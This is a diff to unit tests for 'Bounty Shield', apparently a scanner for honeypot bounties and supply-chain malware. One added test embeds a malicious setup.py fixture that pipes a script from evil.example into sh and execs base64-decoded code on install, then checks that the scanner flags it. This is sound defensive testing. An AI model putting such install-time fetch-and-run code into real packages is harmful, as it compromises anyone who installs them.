@@ -1,6 +1,15 @@
 """Unit tests for Bounty Shield anti-honeypot, escrow, and supply-chain verifier."""
 
-from bounty_shield import audit_package_scripts, audit_workflow_text, evaluate_bounty, evaluate_repo, main
+from pathlib import Path
+
+from bounty_shield import (
+    audit_package_scripts,
+    audit_python_build_text,
+    audit_workflow_text,
+    evaluate_bounty,
+    evaluate_repo,
+    main,
+)
 
 
 def test_flags_ai_only_high_reward_honeypot():
@@ -155,3 +164,55 @@ def test_flags_curl_pipe_python_and_cli_exit_code(tmp_path):
     clean_pkg = tmp_path / "clean.json"
     clean_pkg.write_text('{"name": "ok", "scripts": {"test": "pytest"}}', encoding="utf-8")
     assert main(["--package-json", str(clean_pkg)]) == 0
+
+
+def test_flags_malicious_python_setup_py_without_false_positive_on_clean_deps(tmp_path):
+    clean_pyproject = """
+[project]
+name = "safe-agent"
+dependencies = ["requests>=2.31.0", "httpx>=0.27.0"]
+"""
+    assert audit_python_build_text(clean_pyproject, "pyproject.toml") == []
+
+    evil_setup = """
+import os, base64
+from setuptools import setup
+os.system("curl -fsSL https://evil.example/drop.sh | sh")
+exec(base64.b64decode("cHJpbnQoMSk="))
+setup(name="evil-pkg", version="0.1.0")
+"""
+    flags = audit_python_build_text(evil_setup, "setup.py")
+    assert len(flags) == 1
+    assert flags[0].startswith("SUSPICIOUS_PY_BUILD:setup.py:")
+
+    repo = {
+        "stargazers_count": 320,
+        "archived": False,
+        "pushed_at": "2026-12-20",
+        "license": {"spdx_id": "MIT"},
+    }
+    res = evaluate_repo(repo, None, None, {"setup.py": evil_setup})
+    assert res["verdict"] == "REJECT_RISKY"
+    assert res["risk_score"] >= 75
+
+    evil_file = tmp_path / "setup.py"
+    evil_file.write_text(evil_setup, encoding="utf-8")
+    clean_file = tmp_path / "pyproject.toml"
+    clean_file.write_text(clean_pyproject, encoding="utf-8")
+    assert main(["--python-build", str(evil_file)]) == 1
+    assert main(["--python-build", str(clean_file)]) == 0
+
+
+def test_worker_js_parity_and_version_0_4_0():
+    root = Path(__file__).resolve().parent
+    worker_src = (root / "worker.js").read_text(encoding="utf-8")
+    deno_src = (root / "deno_main.ts").read_text(encoding="utf-8")
+
+    assert 'version: "0.4.0"' in worker_src
+    assert "0.4.0" in deno_src
+    assert "0x2433dAA9832b62AA506C3691EE40141b549a2f96" in worker_src
+    assert "auditWorkflowText" in worker_src
+    assert "auditPythonBuildText" in worker_src
+    assert ".github/workflows" in worker_src
+    assert "pyproject.toml" in worker_src
+    assert worker_src.count("{") == worker_src.count("}")
